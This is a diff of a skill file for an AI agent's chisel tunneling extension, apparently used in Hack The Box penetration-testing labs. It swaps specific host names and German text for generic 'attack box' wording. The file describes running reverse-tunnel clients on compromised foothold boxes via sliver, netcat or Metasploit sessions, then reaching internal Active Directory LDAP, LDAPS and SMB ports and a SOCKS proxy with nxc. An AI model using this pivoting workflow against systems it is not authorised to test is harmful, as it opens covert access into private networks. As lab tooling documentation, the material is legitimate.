@@ -1,6 +1,6 @@
 ---
 name: chisel
-description: "Tunneling skill for the pi-chisel extension: reaching internal networks through a pivot box when kali cannot route there. Covers both directions (kali as chisel server, kali as chisel client), the chisel_connect command generator, tunnel registry probes, and the nxc/impacket workflow against tunnelled ports. Use this skill whenever the task is about pivoting, port forwarding, or running kali tools against a routed-inaccessible network."
+description: "Tunneling skill for the pi-chisel extension: reaching internal networks through a pivot box when attack box cannot route there. Covers both directions (attack box as chisel server, attack box as chisel client), the chisel_connect command generator, tunnel registry probes, and the nxc/impacket workflow against tunnelled ports. Use this skill whenever the task is about pivoting, port forwarding, or running attack box tools against a routed-inaccessible network."
 license: private
 metadata:
   category: security
@@ -10,46 +10,47 @@ metadata:
 # Tunneling — pi-chisel
 
 pi-chisel wraps [chisel](https://github.com/jpillora/chisel) (TCP-over-HTTP)
-behind a **broker daemon that runs on kali**. Tools run on kali against local
+behind a **broker daemon that runs on the attack box**. Tools run on the attack box against local
 ports; the tunnel carries them into the target network.
 
 ## The one rule — and the detail that bites
 
-**The endpoint is always kali.** Whatever the direction, the port your tools
-connect to (`nxc ldap://127.0.0.1:3891`) is a local listener on **kali**, and
-the daemon that owns the chisel processes also runs on **kali**.
+**The endpoint is always the attack box.** Whatever the direction, the port your tools
+connect to (`nxc ldap://127.0.0.1:3891`) is a local listener on the **attack box**, and
+the daemon that owns the chisel processes also runs on the **attack box**.
 
-> ⚠️ **`R:`-ports land on KALI, not halo.** Your bash runs on halo. Verify a
-tunnel with `ss -tlnp` / the daemon logs **via `ssh kali-halo`** (or
-`chisel_probe`/`chisel_tunnels {probe:true}`, die im Daemon auf kali laufen) —
-nie „lokal" auf halo prüfen. Und der **`dest`-Host ist kali's tun0/HTB-VPN-IP**
-(`ssh kali-halo 'ip -o -4 addr show dev tun0'`), nicht `192.168.1.200` (LAN)
-und nicht halo. Wenn die Box kann: sie muss kali auf der tun0 erreichen.
-Läuft der chisel-Server auf kali falsch gebunden oder haste ein `dest` mit
-LAN-IP → Box-Timeout, Registry bleibt leer.
+> ⚠️ **`R:`-ports land on the ATTACK BOX, not the operator host.** Your bash
+runs on the operator host. Verify a tunnel on the attack box (`ss -tlnp` /
+daemon logs over SSH) or via `chisel_probe` / `chisel_tunnels {probe:true}`
+(these run in the daemon on the attack box) — never "locally" on the
+operator host. And the **`dest` host is the attack box's VPN/tun address**
+(whatever the target box can reach it on), not its LAN IP and not the
+operator host. If the chisel server binds wrong or `dest` carries the LAN
+IP → box timeout, registry stays empty. (The concrete host/path mapping for
+this harness is in `pt-environment`.)
 
 ## Two directions, pick by who dials
 
 | Situation | Tool | Who dials whom | `R:` ports land on |
 |---|---|---|---|
-| You have a foothold box; kali cannot route to the target net | `chisel_serve` | **box connects to kali** (kali = server) | kali |
-| A chisel server already exists somewhere (box, VPS); kali should consume it | `chisel_client_start` | **kali connects to remote** (kali = client) | kali |
+| You have a foothold box; the attack box cannot route to the target net | `chisel_serve` | **box connects to the attack box** (attack box = server) | attack box |
+| A chisel server already exists somewhere (box, VPS); the attack box should consume it | `chisel_client_start` | **attack box connects to remote** (attack box = client) | attack box |
 
-The common HTB case is the first: a foothold (GN01, …) is dual-homed into a
-network kali cannot reach (AD 192.168.100.0/24, …).
+The common HTB case is the first: a foothold box is dual-homed into an
+internal network the attack box cannot reach.
 
-## Workflow — kali as server (the usual case)
+## Workflow — attack box as server (the usual case)
 
 ```
 1. chisel_serve { port: 9999 }
-      → chisel server --reverse on kali; returns id, port, client_auth
+      → chisel server --reverse on the attack box; returns id, port, client_auth
 
 2. chisel_connect {
-     dest: "http://10.10.15.211:9999",              # kali's tun0/VPN address — NOT 192.168.1.x
-     tunnels: ["R:3891:192.168.100.1:389",
-               "R:6361:192.168.100.1:636",         # LDAPS — prefer this, see below
-               "R:4451:192.168.100.1:445"],
-     label: "gn01→ad"
+     dest: "http://<ATTACK-BOX-VPN-IP>:9999",       # address the box can reach — NOT the LAN IP
+     tunnels: ["R:3891:<target-ip>:389",
+               "R:6361:<target-ip>:636",           # LDAPS — prefer this, see below
+               "R:4451:<target-ip>:445"],
+     label: "pivot→ad"
    }
       → returns one `nohup chisel client …` command
       → RUN IT ON THE BOX via sliver_exec / nc_exec
@@ -57,8 +58,8 @@ network kali cannot reach (AD 192.168.100.0/24, …).
 3. chisel_tunnels { probe: true }
       → registry shows the client + per-tunnel alive=true/false (TCP probe!)
 
-4. nxc ldaps://127.0.0.1:6361 -u gabby.t -p '…'
-      → runs on kali, through the tunnel
+4. nxc ldaps://127.0.0.1:6361 -u <user> -p '<pass>'
+      → runs on the attack box, through the tunnel
 ```
 
 ### Which tunnels to request
@@ -68,38 +69,38 @@ network kali cannot reach (AD 192.168.100.0/24, …).
   an LDAPS success are different claims; don't mix them up in reports.
 - **One local port per remote port.** Local port is free to pick (`3891`,
   `6361`, `4451`); the remote side must be the exact service host:port.
-- **`R:socks`** gives a SOCKS5 proxy on kali (e.g. `chisel_connect { tunnels:
+- **`R:socks`** gives a SOCKS5 proxy on the attack box (e.g. `chisel_connect { tunnels:
   ["R:socks"] }` → `proxychains` for tools that don't take a port).
   `R:socks` needs the server started with socks5 (chisel_serve `socks5: true`).
 
 ### Working recipe (verified end-to-end)
 
-Der Weg, der auf einer Dual-Homed-Box (z.B. GN01 → AD) funktioniert hat:
+The path that worked on a dual-homed foothold box → internal AD network:
 
 ```
-1. chisel_serve { port: 9999 }                       # Server auf KALI
-2. chisel_connect { dest:"http://<KALI-tun0>:9999",  # tun0-IP! (ssh kali-halo 'ip -o -4 addr show dev tun0')
-                    tunnels:["R:6361:192.168.100.1:636"] }   → Command
-3. Auf der Box: chisel-Binary deployen (upload/execute) und den Command starten
-4. chisel_tunnels { probe: true }                    # R:6361 alive=true auf kali
+1. chisel_serve { port: 9999 }                       # server on the attack box
+2. chisel_connect { dest:"http://<ATTACK-BOX-VPN-IP>:9999",  # VPN/tun IP the box can reach
+                    tunnels:["R:6361:<target-ip>:636"] }   → command
+3. On the box: deploy the chisel binary (upload/execute) and start the command
+4. chisel_tunnels { probe: true }                    # R:6361 alive=true on the attack box
 5. nxc ldaps://127.0.0.1:6361 -u <user> -p '<pass>'
 ```
 
-**Versions-Match beim Box-Binary:** der sicherste Trick ist **dasselbe Binary
-für Server & Client** — kali `/usr/bin/chisel` als Server, und genau dieses
-Binary (per `msf_session_upload local_path=/mnt/halo/chisel` oder
-`ssh kali-halo` + Shared Folder) auf der Box als Client. Vermeidet
-default-Profil-/Version-Mismatches zwischen den chisel-Builds.
+**Version match for the box binary:** the safest trick is **the same binary
+for server & client** — the attack box's `chisel` as server, and that exact
+binary (via `msf_session_upload` from the attack-box path, or SSH + shared
+folder) on the box as client. Avoids profile/version mismatches between
+chisel builds.
 
 ```bash
-# Binary von kali nach halo (falls nötig), dann in den Shared Folder fürs Target:
-scp dudu@192.168.1.200:/usr/bin/chisel ~/shared/kali/chisel
-# > auf der Box: msf_session_upload local_path=/mnt/halo/chisel  (KALI-Pfad!)
+# Binary from the attack box to a shared folder the box can fetch:
+#   (exact host/path mapping — see pt-environment)
+# On the box: msf_session_upload local_path=<attack-box-path>/chisel remote_path=/tmp/chisel
 ```
 
-## Workflow — kali as client (outbound)
+## Workflow — attack box as client (outbound)
 
-Use when a chisel server already exists somewhere and kali should dial it:
+Use when a chisel server already exists somewhere and attack box should dial it:
 
 ```
 1. chisel_client_start {
@@ -112,13 +113,13 @@ Use when a chisel server already exists somewhere and kali should dial it:
 ```
 
 chisel `R:` still means "listener on the dialing side" → listeners land on
-kali, same consumption pattern as above.
+attack box, same consumption pattern as above.
 
 ## Verification discipline
 
 - **Never assume a tunnel works because the process started.** Always
   `chisel_tunnels { probe: true }` (or `chisel_probe { port }`) — `alive` is a
-  real TCP connect on kali. A registered client with `alive:false` means the
+  real TCP connect on the attack box. A registered client with `alive:false` means the
   far side is not answering.
 - If a client registered but a probe is dead: `chisel_logs { kind: "server",
   id: "<server_id>" }` (auth handshake, tunnel open errors) and the client log
@@ -128,19 +129,20 @@ kali, same consumption pattern as above.
 
 ## Details that bite
 
-- **`dest` host must be an address the box can reach kali on** — the tun0/VPN
-  address (e.g. `10.10.15.211`), not the LAN IP. The control channel URL is
+- **`dest` host must be an address the box can reach the attack box on** — the tun0/VPN
+  address (e.g. `10.10.15.211` — the VPN interface address), not the LAN IP. The control channel URL is
   derived from the `dest` host, so a wrong host breaks self-registration too
   (tunnel works, registry never hears of it → `chisel_tunnels` empty).
   Optional override: `chisel_connect { control_url: "http://host:14442/control" }`.
 - **`chisel_serve` auth**: the returned `client_auth` (`user:pass`) is added
   automatically by `chisel_connect` when `dest` matches a managed server —
   don't hand-roll it.
-- **Tunnel ports bind on kali only** (`127.0.0.1` for `R:`). Tools on halo
-  (bladebro/browser) cannot use them directly — run the tool on kali.
-- **`chisel_serve` requires the `chisel` binary on kali**; `chisel_connect`'s
+- **Tunnel ports bind on the attack box only** (`127.0.0.1` for `R:`). Tools on
+  the operator host (e.g. a browser) cannot use them directly — run the tool on
+  the attack box.
+- **`chisel_serve` requires the `chisel` binary on the attack box**; `chisel_connect`'s
   generated box command needs only `chisel` + `curl` on the box.
-- **Cleanup**: `chisel_serve_stop` / `chisel_client_stop` for the kali-side
+- **Cleanup**: `chisel_serve_stop` / `chisel_client_stop` for the attack box-side
   processes; `chisel_close { client_id }` un-registers a box client (and kills
   it only if it is a local chisel process — a remote box process must be
   killed on the box).
@@ -152,8 +154,8 @@ kali, same consumption pattern as above.
 | Tool | Purpose |
 |---|---|
 | `chisel_info` | daemon status, control bind, chisel binary, counts |
-| `chisel_serve` / `chisel_servers` / `chisel_serve_stop` | kali = server (boxes connect) |
-| `chisel_client_start` / `chisel_client_list` / `chisel_client_stop` | kali = client (kali dials out) |
+| `chisel_serve` / `chisel_servers` / `chisel_serve_stop` | attack box = server (boxes connect) |
+| `chisel_client_start` / `chisel_client_list` / `chisel_client_stop` | attack box = client (attack box dials out) |
 | `chisel_connect` | build the box command (`mode=command`) or pre-register (`mode=note`) |
 | `chisel_tunnels` / `chisel_probe` | registry + TCP health probes |
 | `chisel_clients` / `chisel_close` | registry management |
